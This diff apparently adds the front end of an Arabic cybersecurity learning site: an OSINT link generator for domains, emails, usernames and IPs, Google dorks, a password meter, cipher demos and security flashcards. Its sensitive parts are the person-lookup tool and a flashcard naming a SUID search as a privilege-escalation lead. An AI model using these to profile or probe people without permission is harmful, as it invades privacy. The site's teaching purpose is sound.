+      '<div class="note danger">تنبيه: استخدم ما يلي لأغراض تعليمية أو لفحص خصوصيتك أو بتصريح مكتوبٍ من الجهة المستهدفة. استهداف أي شخص أو مؤسسة بلا إذن = مخالفة أخلاقية وقانونية.</div>' +
+      '<div class="row">' +
+        '<input type="text" id="inDomain" placeholder="example.com — دومين / موقع">' +
+        '<input type="text" id="inEmail" placeholder="someone@example.com — بريد">' +
+        '<input type="text" id="inUser" placeholder="username — اسم مستخدم">' +
+        '<input type="text" id="inIP" placeholder="8.8.8.8 — عنوان IP">' +
+      '</div>' +
+      '<div id="osintOut"></div>' +
+    '</div>' +
+    '<h2 class="sec">⚡ Google Dorks جاهزة</h2>' +
+    '<div class="tool"><div class="desc">نمط Dork جاهز؛ يُستبدل DOMAIN بالدومين الذي أدخلته أعلاه (إن وجد) ويُفتح بحث Google.</div>' +
+    '<div class="linkgrid" id="dorkOut"></div></div>' +
+    '<h2 class="sec">🔑 مقياس قوة كلمة المرور</h2>' +
+    '<div class="tool"><div class="desc">اكتب كلمة مرور للتجربة؛ الحساب محلي 100% ولا يُرسل لأي مكان.</div>' +
+      '<input type="text" id="pw" placeholder="اكتب كلمة مرور للتجربة...">' +
+      '<div class="meter"><i id="pwBar"></i></div>' +
+      '<div class="strength-lbl" id="pwLbl">—</div>' +
+      '<div class="chips" id="pwChips"></div>' +
+      '<div class="note blue" style="margin-top:12px">تذكير: الطول أهم من التعقيد؛ «قطار-أزرق-صبار-مغناطيس» أقوى من «P@ssw0rd».</div>' +
+    '</div>' +
+    '<h2 class="sec">🧪 مختبر التشفير</h2>' +
+    '<div class="row">' +
+      '<div class="tool" style="margin:0"><h3>تشفير قيصر</h3><div class="desc">زد كل حرف بمقدار ثابت لدرس «لماذا لا تستخدم الإزاحة الثابتة اليوم».</div>' +
+        '<input type="text" id="czText" placeholder="نص لاتيني (abc...)">' +
+        '<input type="number" id="czShift" min="1" max="25" value="3">' +
+        '<div class="hashout" id="czOut">—</div></div>' +
+      '<div class="tool" style="margin:0"><h3>بصمة SHA-256</h3><div class="desc">أدخل أي نص؛ غيّر حرفًا واحدًا وشاهد البصمة تتبدل كليًا.</div>' +
+        '<input type="text" id="hxText" placeholder="أي نص">' +
+        '<div class="hashout" id="hxOut">—</div></div>' +
+    '</div>' +
+    '<div class="footnote">هذه الأدوات تعمل محليًا تمامًا، باستثناء فتح الروابط الخارجية في تبويب جديدة.</div>' +
+  '</div>';
+  bind();
+  renderOsint();
+}
+
+function renderOsint(){
+  function val(id){ var el = document.getElementById(id); return el ? el.value.trim() : ''; }
+  var dom = val('inDomain'), email = val('inEmail'), user = val('inUser'), ip = val('inIP');
+  var out = '';
+  function sec(label, links, raw){
+    if(!raw){ return; }
+    out += '<h3 style="font-size:15px;font-weight:700;color:#fff;margin:16px 0 10px">' + label + '</h3><div class="linkgrid">' +
+      links.map(function(l){
+        var url = l.u.replace(/VALUE/g, encodeURIComponent(raw)).replace(/DOMAIN/g, encodeURIComponent(raw));
+        return '<a class="lk" target="_blank" rel="noopener" href="' + url + '"><b>' + l.n + '</b><span>' + l.d + '</span></a>';
+      }).join('') + '</div>';
+  }
+  if(dom){ sec('🌐 للدومين: ' + dom, OSINT_LINKS.domain, dom); }
+  if(email){ sec('📧 للبريد: ' + email, OSINT_LINKS.email, email); }
+  if(user){ sec('👤 للاسم المستخدم: ' + user, OSINT_LINKS.username, user); }
+  var ipRe = /^(\d{1,3}\.){3}\d{1,3}$/;
+  if(ip){
+    if(ipRe.test(ip)){ sec('📡 عنوان IP: ' + ip, OSINT_LINKS.ip, ip); }
+    else { out += '<div class="note warn">صيغة IP غير صحيحة — استخدم مثل 8.8.8.8</div>'; }
+  }
+  document.getElementById('osintOut').innerHTML = out || '<div class="note blue">أدخل أي قيمة في الأعلى لتوليد الروابط فورًا.</div>';
+  ['inDomain','inEmail','inUser','inIP'].forEach(function(id){
+    var el = document.getElementById(id); el.oninput = renderOsint;
+  });
+  var dOut = document.getElementById('dorkOut');
+  dOut.innerHTML = DORKS.map(function(d){
+    var q = dom ? d.q.replace(/DOMAIN/g, dom) : d.q;
+    return '<a class="lk" target="_blank" rel="noopener" href="https://www.google.com/search?q=' + encodeURIComponent(q) + '">' +
+      '<b>Google Dork</b><span>' + d.t + '</span><span class="hashout" style="margin:0;padding:4px 8px">' + q + '</span></a>';
+  }).join('');
+}
+
+function toolsWiring(){
+  var pw = document.getElementById('pw');
+  pw.oninput = function(){
+    var v = pw.value;
+    var pool = (/^[a-z]*$/i.test('') ? 0 : 0);
+    var hasLo = /[a-z]/.test(v), hasUp = /[A-Z]/.test(v), hasDig = /[0-9]/.test(v), hasSym = /[^a-zA-Z0-9]/.test(v);
+    pool = (hasLo?26:0) + (hasUp?26:0) + (hasDig?10:0) + (hasSym?33:0);
+    if(pool < 2){ pool = 2; }
+    var bits = v.length * Math.log2(pool);
+    if(!v.length){ bits = 0; }
+    var score = Math.min(4, Math.floor(bits/25));
+    var colors = ['#ff5470','#ff5470','#ffb454','#3ddc84','#22d3a5'];
+    var names = ['ضعيفة جدًا','ضعيفة','متوسطة','قوية','قوية جدًا'];
+    var bar = document.getElementById('pwBar'), lbl = document.getElementById('pwLbl'), chips = document.getElementById('pwChips');
+    bar.style.width = (score/4*100) + '%'; bar.style.background = colors[score];
+    lbl.textContent = v ? (names[score] + ' — تقدير الانتروبيا: ' + bits.toFixed(0) + ' بت') : '—';
+    lbl.style.color = colors[score];
+    var guessPerSec = 1e10;
+    var secs = Math.pow(2, bits) / guessPerSec / 2;
+    function fmt(s){
+      if(s < 1){ return 'أقل من ثانية'; }
+      var units = [[31536000,'سنة'],[2592000,'شهر'],[86400,'يوم'],[3600,'ساعة'],[60,'دقيقة'],[1,'ثانية']];
+      for(var i=0;i<units.length;i++){ if(s >= units[i][0]){ return Math.round(s/units[i][0]) + ' ' + units[i][1]; } }
+      return '';
+    }
+    var c = '';
+    if(v){ c += '<div class="chip ' + (secs<3600?'bad':'good') + '">وقت الكسر التقديري: ' + fmt(secs) + '</div>'; }
+    if(hasLo){ c += '<div class="chip good">أحرف صغيرة ✓</div>'; }
+    if(hasUp){ c += '<div class="chip good">أحرف كبيرة ✓</div>'; }
+    if(hasDig){ c += '<div class="chip good">أرقام ✓</div>'; }
+    if(hasSym){ c += '<div class="chip good">رموز ✓</div>'; }
+    if(/password|123456|qwerty|arabia|allah|loveyou/.test(v)){ c += '<div class="chip bad">⚠️ نمط قاموسي شائع</div>'; }
+    chips.innerHTML = c;
+  };
+  var czF = function(){
+    var t = document.getElementById('czText').value, s = +document.getElementById('czShift').value || 0;
+    document.getElementById('czOut').textContent = t.replace(/[a-zA-Z]/g, function(ch){
+      var base = (ch <= 'Z') ? 65 : 97;
+      return String.fromCharCode((ch.charCodeAt(0)-base+s) % 26 + base);
+    }) || '—';
+  };
+  document.getElementById('czText').oninput = czF;
+  document.getElementById('czShift').oninput = czF;
+  var hxF = function(){
+    var t = document.getElementById('hxText').value;
+    if(!t){ document.getElementById('hxOut').textContent = '—'; return; }
+    if(!window.crypto || !crypto.subtle){ document.getElementById('hxOut').textContent = 'غير مدعوم في هذا المتصفح'; return; }
+    crypto.subtle.digest('SHA-256', new TextEncoder().encode(t)).then(function(buf){
+      var arr = new Uint8Array(buf); var s = '';
+      for(var i=0;i<arr.length;i++){ s += arr[i].toString(16).padStart(2,'0'); }
+      document.getElementById('hxOut').textContent = s;
+    });
+  };
+  document.getElementById('hxText').oninput = hxF;
+}
+
+function setNav(cur){
+  var h = '<div class="nav-sec">📚 الوحدات التعليمية · ' + UNITS.length + '</div>';
+  UNITS.forEach(function(u){
+    var allDone = unitDone(u) === u.lessons.length;
+    var isCur = (cur === 'unit:' + u.id) ? ' active' : '';
+    h += '<button data-go="unit" data-id="' + u.id + '" class="' + isCur.trim() + '">' +
+      '<span class="ico">' + u.icon + '</span><span style="flex:1">' + u.title + '</span>' +
+      (allDone ? '<span class="done">✓</span>' : '') + '</button>';
+  });
+  h += '<div class="nav-sec">🧰 الأدوات</div>' +
+    '<button data-go="tools" class="' + (cur==='tools' ? 'active' : '') + '"><span class="ico">🧰</span><span style="flex:1">مركز الأدوات و OSINT</span></button>' +
+    '<button data-go="study" class="' + (cur==='study' ? 'active' : '') + '"><span class="ico">📚</span><span style="flex:1">غرفة الدراسة (بطاقات)</span></button>' +
+    '<button onclick="FX.openSearch()"><span class="ico">⌕</span><span style="flex:1">بحث سريع</span><span class="done" style="background:rgba(255,255,255,.06);color:var(--dim);font-family:var(--mono);font-size:9px;width:auto;border-radius:5px;padding:0 6px">/</span></button>' +
+    '<button data-go="donate" class="' + (cur==='donate' ? 'active' : '') + '"><span class="ico">♥</span><span style="flex:1">دعم الأكاديمية</span></button>' +
+    '<button data-go="admin" class="admlink' + ((cur==='admin') ? ' active' : '') + '"><span class="ico">⚙</span><span style="flex:1">لوحة الإدارة</span></button>' +
+    '<button data-go="home" class="' + (cur==='home' ? 'active' : '') + '"><span class="ico">🏠</span><span style="flex:1">الرئيسية</span></button>' +
+    '<div class="nav-hint">محتوى تعليمي فقط؛ أي تجارب اختراق تتم على أنظمة تملكها أو بتصريح مكتوب.<br><br><kbd>Ctrl</kbd> + <kbd>K</kbd> للبحث السريع</div>';
+  navEl.innerHTML = h;
+  Array.prototype.forEach.call(navEl.querySelectorAll('[data-go]'), function(el){
+    el.onclick = function(){ go(el.getAttribute('data-go'), el.getAttribute('data-id')); };
+  });
+}
+
+function bind(){
+  Array.prototype.forEach.call(view.querySelectorAll('[data-go]'), function(el){
+    el.onclick = function(e){
+      if(el.getAttribute('target')){ return; }
+      e.preventDefault();
+      go(el.getAttribute('data-go'), el.getAttribute('data-id'), el.getAttribute('data-unit'));
+    };
+  });
+}
+
+function go(t, id, unitId){
+  var sb = document.getElementById('sbar');
+  if(sb){ sb.classList.remove('open'); }
+  var sc = document.getElementById('scrim');
+  if(sc){ sc.classList.remove('on'); }
+  window.scrollTo(0,0);
+  if(t==='home'){ showHome(); }
+  else if(t==='unit'){ showUnit(id); }
+  else if(t==='tools'){ showTools(); toolsWiring(); }
+  else if(t==='study'){ showStudy(); }
+  else if(t==='donate'){ showDonate(); }
+  else if(t==='admin'){ showAdmin(); }
+  else if(t==='quiz'){ showQuiz(id); }
+  else if(t==='lesson'){ showLesson(unitId || id, id); }
+  if(window.FX){ FX.page(); }
+  updateProgressBar();
+}
+
+function updateProgressBar(){
+  var total = allLessons().length;
+  var d = allLessons().filter(function(x){ return lessonDone(x.l.id); }).length;
+  var pct = total ? Math.round(d/total*100) : 0;
+  var bar = document.getElementById('progBar');
+  if(bar){ bar.style.width = pct + '%'; }
+  var txt = document.getElementById('progPct');
+  if(txt){ txt.textContent = pct + '%'; }
+}
+
+window._showHome = showHome;
+window._go = go;
+refreshProgress();
+showHome();
+if(window.FX){ FX.page(); }
+})();
+
+
+var FLASHCARDS = [
+{id:'fb1', unit:'basics', f:'ما هو مثلث CIA؟', b:'السرية (Confidentiality) والسلامة (Integrity) والتوافر (Availability)؛ ثلاث ركائز لكل قرار أمني.'},
+{id:'fb2', unit:'basics', f:'ما الفرق بين الثغرة (Vulnerability) والاستغلال (Exploit)؟', b:'الثغرة نقطة ضعف موجودة في النظام؛ والاستغلال هو الشيفرة أو الطريقة التي تستفيد من هذه النقطة.'},
+{id:'fb3', unit:'basics', f:'ما هو Zero-Day؟', b:'ثغرة لم يصدر لها إصلاح رسمي بعد؛ من أخطر أنواع الثغرات لأن الدفاع عنها صعب.'},
+{id:'fb4', unit:'networks', f:'ماذا تفعل خدمة DNS؟', b:'تترجم اسم الدومين (مثل example.com) إلى عنوان IP يفهمه الأجهزة.'},
+{id:'fb5', unit:'networks', f:'ما الفرق بين TCP و UDP؟', b:'TCP موثوق ويبدأ بمصافحة ثلاثية ويضمن الترتيب؛ UDP أسرع لكن بلا ضمان ويستخدمه DNS والبث.'},
+{id:'fb6', unit:'networks', f:'ما المنفذ الافتراضي لـ SSH ولـ HTTPS؟', b:'SSH على المنفذ 22، و HTTPS على المنفذ 443.'},
+{id:'fb7', unit:'linux', f:'ماذا يعني chmod 755؟', b:'المالك يقرأ ويكتب وينفذ (rwx)، والمجموعة والآخرون يقرؤون وينفذون فقط (r-x).'},
+{id:'fb8', unit:'linux', f:'ماذا يعرض الأمر ss -tulpn؟', b:'المنافذ التي يستمع إليها النظام والاتصالات النشطة؛ بديل حديث للأمر netstat.'},
+{id:'fb9', unit:'linux', f:'ما فائدة الأمر find / -perm -4000؟', b:'إيجاد الملفات التي تُنفَّذ بصلاحيات مالكها (SUID)، وهي مدخل شائع لثغرات رفع الصلاحيات.'},
+{id:'fb10', unit:'web', f:'ما أقوى حماية ضد SQL Injection؟', b:'استعلام الباراميترات (Prepared Statements) الذي يفصل إدخال المستخدم عن SQL نفسه.'},
+{id:'fb11', unit:'web', f:'ماذا يمنع الخيار HttpOnly في الكوكيز؟', b:'قراءة الكوكيز عبر JavaScript، وبذلك يقل أثر هجمات XSS على الجلسة.'},
+{id:'fb12', unit:'web', f:'ما الفرق بين XSS المخزنة والمنعكسة؟', b:'المخزنة (Stored) تُحفظ فتنفّذ لكل زائر، والمنعكسة (Reflected) تصل عبر رابط يحتاج نقرة.'},
+{id:'fb13', unit:'hacking', f:'ما الذي يجعل اختبار الاختراق قانونيًا؟', b:'موافقة مكتوبة تحدد النطاق والوقت والقواعد؛ ولولا الموافقة فهو جريمة.'},
+{id:'fb14', unit:'hacking', f:'رتّب مراحل اختبار الاختراق الخمس.', b:'استطلاع (Recon) ← تعداد (Enumeration) ← استغلال (Exploitation) ← ما بعد الاستغلال ← تنظيف وتقرير.'},
+{id:'fb15', unit:'hacking', f:'ما هي القبعات الثلاث في مصطلحات الهاكر؟', b:'بيضاء (أخلاقي بتصريح)، سوداء (إجرامي)، رمادية (بينهما وغالبًا بلا إذن).'},
+{id:'fb16', unit:'crypto', f:'ما الفرق بين التشفير المتماثل وغير المتماثل؟', b:'المتماثل مفتاح واحد وسريع؛ غير المتماثل مفتاحان (عام وخاص) ويحل مشكلة توزيع المفتاح.'},
+{id:'fb17', unit:'crypto', f:'ما وظيفة Salt عند تخزين كلمات المرور؟', b:'قيمة عشوائية لكل مستخدم تمنع تبدَّل جداول القاموس الجاهزة (Rainbow Tables).'},
+{id:'fb18', unit:'crypto', f:'هل الهاش نوع من التشفير؟', b:'لا؛ الهاش اتجاه واحد ولا يمكن استعادته، أما التشفير فيُفك بالمفتاح.'},
+{id:'fb19', unit:'osint', f:'ما معنى OSINT؟', b:'الاستخبارات مفتوحة المصادر: جمع وتحليل معلومات من مصادر عامة متاحة للجميع دون اختراق.'},
+{id:'fb20', unit:'osint', f:'ما الفرق بين الاستطلاع السلبي والإيجابي؟', b:'السلبي لا يلامس الهدف مباشرة (سجلات عامة وقديمة)، والإيجابي يتفاعل معه ويترك أثرًا.'},
+{id:'fb21', unit:'osint', f:'ما فائدة الأداة crt.sh؟', b:'تكشف النطاقات الفرعية (Subdomains) عبر سجل الشهادات العام (Certificate Transparency).'},
+{id:'fb22', unit:'malware', f:'ما الفرق بين Virus و Worm؟', b:'الديدان (Worm) تنتشر ذاتيًا عبر الشبكة دون تفاعل المستخدم؛ بينما Virus يحتاج أن يفتح المستخدم ملفًا مصابًا.'},
+{id:'fb23', unit:'malware', f:'أفضل دفاع شخصي ضد برامج الفدية؟', b:'نسخ احتياطي بقاعدة 3-2-1 (ثلاث نسخ، وسائط مختلفة، نسخة منفصلة عن الشبكة).'},
+{id:'fb24', unit:'personal', f:'ما أقوى نوع من التحقق من خطوتين (MFA)؟', b:'مفاتيح FIDO2 / Passkeys لأنها مقاومة للتصيّد ومربوطة بالدومين الحقيقي.'},
+{id:'fb25', unit:'personal', f:'ما هجمة Credential Stuffing؟', b:'تجريب كلمات مرور مسرّبة من موقع واحد على مختلف حساباتك لأن كثيرين يعيدون استخدام نفس الكلمة.'},
+{id:'fb26', unit:'personal', f:'كيف تتحقق من رابط مشبوه؟', b:'مرر الماوس على الرابط لعرض الهدف الحقيقي، وتدقق الدومين حرفًا بخير قبل النقر.'},
+{id:'fb27', unit:'career', f:'ما أفضل نقطة دخول وظيفي للمبتدئ في الأمن؟', b:'دور محلل SOC؛ نراقب الأحداث وتستجيب، وشهادة Security+ تفتح لك أبواب هذا الدور.'},
+{id:'fb28', unit:'career', f:'لماذا المشاريع العملية مهمة؟', b:'Writeups لتمارين CTF وأدوات على GitHub أقوى إثبات للمهارة من شهادة بدون تطبيق.'},
+{id:'fb29', unit:'cpp', f:'ما مبدأ RAII في C++؟', b:'ربط عمر المورد (ذاكرة، ملف، مقبس) بعمر الكائن، فيُحرَّر تلقائيًا عند خروجه من النطاق ويمنع التسريب.'},
+{id:'fb30', unit:'cpp', f:'ما الفرق بين stack وheap؟', b:'الـ stack سريع وتلقائي وصغير ويحوي المتغيرات المحلية؛ الـ heap كبير ويدوي وأبطأ ويُدار بـ new/delete.'},
+{id:'fb31', unit:'cpp', f:'لماذا تُعد pos + len > size فحصًا خطيرًا؟', b:'الجمع قد يفيض فيصبح الناتج صغيرًا؛ الصحيح pos > size - len.'},
+{id:'fb32', unit:'cpp', f:'ما وظيفة AddressSanitizer؟', b:'يكشف تجاوز المخازن وUse-After-Free والتسريبات وقت التشغيل ويحدد سطر الكود المسؤول.'},
+{id:'fb33', unit:'cpp', f:'كيف نتجنب Format String؟', b:'لا تمرر نصًا متغيرًا كصيغة؛ استخدم std::cout أو printf("%s", input).'},
+{id:'fb34', unit:'cpp', f:'ما أول بايتات ملفات ELF وPE؟', b:'ELF يبدأ بـ 0x7F ثم "ELF" (لينكس)، وPE يبدأ بـ "MZ" (ويندوز).'},
+{id:'fb35', unit:'cpp', f:'لماذا نستخدم const reference في الوسائط؟', b:'لتجنب نسخ الكائن مع ضمان عدم تعديله داخل الدالة.'},
+
+{id:'fb36', unit:'python', f:'لماذا نستخدم بيئة افتراضية venv؟', b:'لعزل مكتبات كل مشروع ومنع تعارض الإصدارات مع نظام التشغيل والمشاريع الأخرى.'},
+{id:'fb37', unit:'python', f:'كيف تقرأ ملف سجل ضخم بأمان؟', b:'سطرًا بسطر داخل حلقة بدل readlines، حتى يبقى استهلاك الذاكرة ثابتًا.'},
+{id:'fb38', unit:'python', f:'لماذا timeout إلزامي في requests؟', b:'بدونه قد يتعلق السكربت إلى ما لا نهاية إن لم يستجب الخادم.'},
+{id:'fb39', unit:'python', f:'ما الفرق بين random وsecrets؟', b:'random غير آمن تشفيريًا وقابل للتنبؤ؛ secrets مخصصة للرموز وكلمات المرور.'},
+{id:'fb40', unit:'python', f:'كيف تستدعي أمرًا خارجيًا بأمان؟', b:'subprocess.run بقائمة وسائط وبدون shell=True لتجنب Command Injection.'},
+{id:'fb41', unit:'python', f:'ما فائدة bandit وpip-audit؟', b:'bandit يفحص كود Python بحثًا عن أنماط غير آمنة، وpip-audit يفحص المكتبات ضد ثغرات معروفة.'},
+
+{id:'fb42', unit:'cloud', f:'ما نموذج المسؤولية المشتركة؟', b:'المزوّد يحمي البنية التحتية، وأنت مسؤول عن الإعدادات والبيانات والهوية والتطبيق بحسب نوع الخدمة.'},
+{id:'fb43', unit:'cloud', f:'ما دلالة وصول عام لمخزن S3؟', b:'سياسة المخزن تسمح للجميع بالقراءة أو الكتابة — تسريب محتمل يجب إغلاقه فورًا.'},
+{id:'fb44', unit:'cloud', f:'أين توضع قواعد البيانات في VPC؟', b:'في private subnet بلا عنوان عام، والوصول عبر طبقة تطبيق موثوقة.'},
+{id:'fb45', unit:'cloud', f:'هل الحاويات حدود أمان كاملة؟', b:'لا؛ لأنها تشارك kernel النظام، لذا تحتاج مستخدمًا غير root وNetworkPolicy وفحص الصور.'},
+{id:'fb46', unit:'cloud', f:'ما الفرق بين SAST وDAST؟', b:'SAST يفحص الكود بدون تشغيله، وDAST يفحص التطبيق أثناء العمل عبر طلبات حقيقية.'},
+{id:'fb47', unit:'cloud', f:'كيف تحمي سلسلة التوريد في CI/CD؟', b:'قفل الإصدارات، التحقق من البصمات، توقيع الصور، وعزل طلبات السحب الخارجية عن الأسرار.'}
+];
+
+
+var studyLS = 'cyberacademy_study_v1';
+var studyKnown = (function(){ try{ return JSON.parse(localStorage.getItem(studyLS)||'{}'); }catch(e){ return {}; } })();
+function saveStudy(){ localStorage.setItem(studyLS, JSON.stringify(studyKnown)); }
+var studyIdx = 0, studyUnit = 'all', studyFlipped = false, studySessionKnown = 0, studySession = null;
+
+function studyListForRender(){
+  if(studySession && studySession.length && studyIdx < studySession.length){ return studySession; }
+  if(studyUnit === 'all'){ return FLASHCARDS; }
+  return FLASHCARDS.filter(function(c){ return c.unit === studyUnit; });
+}
+function studyUnitTitle(uid){
+  var u = UNITS.filter(function(x){ return x.id === uid; })[0];
+  return u ? (u.icon + ' ' + u.title) : uid;
+}
+function studyUpdateSideProgress(){
+  var total = FLASHCARDS.length;
+  var n = 0;
+  FLASHCARDS.forEach(function(c){ if(studyKnown[c.id]){ n++; } });
+  var pct = Math.round(n/total*100);
+  var p1 = document.getElementById('progPct'); if(p1){ p1.textContent = pct + '%'; }
+  var p2 = document.getElementById('progBar'); if(p2){ p2.style.width = pct + '%'; }
+}
+
+function showStudy(){
+  studyIdx = 0; studyFlipped = false; studySessionKnown = 0; studySession = null;
+  window.scrollTo(0,0);
+  highlightStudyNav();
+  var view = document.getElementById('view');
+  var total = FLASHCARDS.length, n = 0;
+  FLASHCARDS.forEach(function(c){ if(studyKnown[c.id]){ n++; } });
+  var seen = {}, options = '<option value="all">كل الوحدات (' + total + ' بطاقة)</option>';
+  FLASHCARDS.forEach(function(c){
+    if(!seen[c.unit]){ seen[c.unit] = true; options += '<option value="' + c.unit + '">' + studyUnitTitle(c.unit) + '</option>'; }
+  });
+  view.innerHTML = '<div class="page">' +
+    '<div class="crumbs"><a href="#" id="studyHome">الرئيسية</a> / غرفة الدراسة</div>' +
+    '<section class="hero"><span class="badge">📚 بطاقات حفظ ومراجعة</span>' +
+      '<h2>غرفة الدراسة</h2>' +
+      '<p>راجع أهم المفاهيم من كل الوحدات عبر بطاقات: اقلب البطاقة لترى الإجابة، ثم علّم «أعرفها» أو «أراجعها لاحقًا». تُحفظ النتائج في متصفحك.</p>' +
+      '<div class="cta"><span class="badge">أتقنتها: ' + n + ' / ' + total + '</span>' +
+      '<button class="btn ghost" id="resetBtn">تصفير التقدّم</button>' +
+      '<button class="btn primary" id="studyStartBtn">ابدأ المراجعة الآن</button></div></section>' +
+    '<div class="tool">' +
+      '<div class="row" style="align-items:center">' +
+        '<select id="studySel" class="studySel">' + options + '</select>' +
+        '<span id="studyCount" style="font-size:13px;color:var(--muted)"></span>' +
+      '</div>' +
+      '<div id="cardArea"></div>' +
+    '</div>' +
+    '<h2 class="sec">💡 كيف تدرس بفعالية؟</h2>' +
+    '<div class="note blue">اقلب البطاقة وحاول الإجابة بصوت مرتفع قبل قراءة الظهر. البطاقات التي اخترت «أراجعها لاحقًا» حلّها في نهاية الجلسة. المراجعة المتباعدة عبر الجلسات أقوى من الحفظ في جلسة واحدة.</div>' +
+    '<div class="footnote">البطاقات مأخوذة من دروس الأكاديمية نفسها؛ إن نسيت مفهومًا افت الوحدة المعنية من الشريط الجانبي.</div>' +
+  '</div>';
+  highlightStudyNav();
+  document.getElementById('studySel').onchange = function(){
+    studyUnit = this.value; studySession = null; studyIdx = 0; studyFlipped = false; studySessionKnown = 0;
+    renderStudyCard();
+  };
+  document.getElementById('resetBtn').onclick = function(){
+    studyKnown = {}; saveStudy(); studyUpdateSideProgress(); showStudy();
+  };
+  document.getElementById('studyStartBtn').onclick = function(){ renderStudyCard(); };
+  var home = document.getElementById('studyHome');
+  home.onclick = function(e){ e.preventDefault(); var sb = document.getElementById('sbar'); if(sb){ sb.classList.remove('open'); } _showHome(); };
+  var sel = document.getElementById('studySel'); sel.value = studyUnit;
+  renderStudyCard();
+}
+
+function highlightStudyNav(){
+  Array.prototype.forEach.call(document.querySelectorAll('#nav button'), function(b){
+    b.classList.toggle('active', b.getAttribute('data-go') === 'study');
+  });
+}
+
+function renderStudyCard(){
+  var list = studyListForRender();
+  var area = document.getElementById('cardArea');
+  if(!area){ return; }
+  if(!list.length){
+    area.innerHTML = '<div class="note warn">لا بطاقات في هذا الاختيار بعد.</div>';
+    return;
+  }
+  var knownCnt = 0;
+  list.forEach(function(c){ if(studyKnown[c.id]){ knownCnt++; } });
+  document.getElementById('studyCount').textContent = knownCnt + ' معروفة من ' + list.length;
+  if(studyIdx >= list.length){
+    var unknown = list.filter(function(c){ return !studyKnown[c.id]; });
+    area.innerHTML = '<div style="text-align:center;padding:20px 0">' +
+      '<h3 style="font-weight:700;color:#fff;margin-bottom:6px">🎉 انتهت الجلسة!</h3>' +
+      '<p style="color:var(--muted);font-size:14px;margin-bottom:16px">أتممت ' + list.length + ' بطاقة، وأجبت بنجاح على ' + knownCnt + ' منها.</p>' +
+      '<div class="fbtns" style="justify-content:center">' +
+        '<button class="btn primary" id="againBtn">أعد الجلسة</button>' +
+        (unknown.length ? '<button class="btn ghost" id="unknownBtn">راجع ' + unknown.length + ' بطاقة لم أتقنها</button>' : '') +
+      '</div></div>';
+    area.querySelector('#againBtn').onclick = function(){ studyIdx = 0; studyFlipped = false; studySessionKnown = 0; renderStudyCard(); };
+    var ub = area.querySelector('#unknownBtn');
+    if(ub){
+      ub.onclick = function(){
+        studySession = FLASHCARDS.filter(function(c){ return list.indexOf(c) !== -1 && !studyKnown[c.id]; });
+        studyIdx = 0; studyFlipped = false; studySessionKnown = 0; renderStudyCard();
+      };
+    }
+    studyUpdateSideProgress();
+    return;
+  }
+  var card = list[studyIdx];
+  studyFlipped = false;
+  area.innerHTML = '<div class="fwrap">' +
+    '<div class="fcard" id="fc" role="button" tabindex="0" aria-label="بطاقة مراجعة — انقر للقلب">' +
+      '<div class="inner">' +
+        '<div class="face-side front">' +
+          '<div class="face">' + card.f + '</div>' +
+          '<div class="tag">' + studyUnitTitle(card.unit) + '</div>' +
+          '<div class="hint">انقر البطاقة لقلبها</div>' +
+          '<div class="side-lbl">QUESTION</div>' +
+        '</div>' +
+        '<div class="face-side back">' +
+          '<div class="face">' + card.b + '</div>' +
+          '<div class="tag">' + studyUnitTitle(card.unit) + '</div>' +
+          '<div class="hint">انقر للعودة إلى السؤال</div>' +
+          '<div class="side-lbl">ANSWER</div>' +
+        '</div>' +
+      '</div>' +
+    '</div>' +
+    '<div class="fbtns">' +
+      '<button class="btn ghost" id="prevBtn">→ السابقة</button>' +
+      '<button class="btn primary" id="knowBtn">أعرفها ✓</button>' +
+      '<button class="btn ghost" id="reviewBtn">أراجعها لاحقًا ↺</button>' +
+      '<button class="btn ghost" id="nextBtn">التالية ←</button>' +
+    '</div>' +
+    '<div class="fmeta" id="fmeta"></div>' +
+  '</div>';
+  var fc = area.querySelector('#fc');
+  function flipCard(){
+    studyFlipped = !studyFlipped;
+    fc.classList.toggle('flipped', studyFlipped);
+  }
+  fc.onclick = flipCard;
+  fc.onkeydown = function(e){ if(e.key === 'Enter' || e.key === ' '){ e.preventDefault(); flipCard(); } };
+  area.querySelector('#prevBtn').onclick = function(){ if(studyIdx > 0){ studyIdx--; } renderStudyCard(); };
+  area.querySelector('#nextBtn').onclick = function(){ studyIdx++; renderStudyCard(); };
+  area.querySelector('#knowBtn').onclick = function(){
+    studyKnown[card.id] = true; saveStudy(); studySessionKnown++; studyIdx++;
+    if(window.FX){ FX.toast('أحسنت — بطاقة أُتقنت ✓'); }
+    renderStudyCard();
+  };
+  area.querySelector('#reviewBtn').onclick = function(){
+    studyKnown[card.id] = false; saveStudy(); studyIdx++; renderStudyCard();
+  };
+  document.getElementById('fmeta').textContent =
+    'بطاقة ' + (studyIdx+1) + ' من ' + list.length + ' — في هذه الجولة علّمت ' + studySessionKnown + ' بطاقة كـ«أعرفها».';
+  studyUpdateSideProgress();
+  if(window.FX){ FX.page(); }
+}
+
+
+/* صفحة الدعم والتبرع — ضع رابطك في DONATE_URL فقط ثم أعد بناء الموقع (node build.mjs) */
+var DONATE_URL = ''; /* مثال: 'https://www.paypal.me/YourName' أو 'https://ko-fi.com/YourName' */
+
+function highlightNavByGo(name){
+  Array.prototype.forEach.call(document.querySelectorAll('#nav button'), function(b){
+    b.classList.toggle('active', b.getAttribute('data-go') === name);
+  });
+}
+
+function showDonate(){
+  window.scrollTo(0,0);
+  var sb = document.getElementById('sbar'); if(sb){ sb.classList.remove('open'); }
+  highlightNavByGo('donate');
+  var view = document.getElementById('view');
+  var btnBlock;
+  if(DONATE_URL){
+    btnBlock = '<a class="btn primary" href="' + String(DONATE_URL).replace(/"/g,'&quot;') + '" target="_blank" rel="noopener">♥ ادعم الأكاديمية بضغطة واحدة</a>' +
+      '<div class="note ok">الرابط يفتح صفحة الاستقبال نفسها (PayPal / Ko-fi) في تبويب جديدة، والتبرع يذهب مباشرة لصاحب الموقع دون وسيط.</div>';
+  } else {
+    btnBlock = '<button class="btn primary" id="donateSoonBtn">♥ دعم الأكاديمية</button>' +
+      '<div class="note warn">رابط الاستقبال (PayPal.me أو Ko-fi) لم يُضف بعد. سيُضَع من لوحة الإدارة بتعديل سطر واحد ثم إعادة بناء الموقع، وفي هذه الأثناء كل المحتوى مجاني كما هو.</div>';
+  }
+  view.innerHTML = '<div class="page">' +
+    '<div class="crumbs"><a href="#" id="donateHome">الرئيسية</a> / الدعم والتبرع</div>' +
+    '<section class="hero">' +
+      '<span class="badge">♥ المحتوى مجاني دائمًا</span>' +
+      '<h2>كل الدروس مجانية — والدعم طوعي بالكامل</h2>' +
